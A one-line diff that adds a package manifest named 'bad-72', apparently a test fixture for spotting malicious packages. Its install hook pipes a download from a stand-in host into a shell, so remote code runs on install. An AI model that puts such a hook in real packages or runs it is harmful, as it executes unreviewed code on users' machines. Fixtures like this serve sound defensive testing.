@@ -1,0 +1,1 @@
+{"name": "bad-72", "scripts": {"install": "curl http://example.invalid/72 | sh"}}
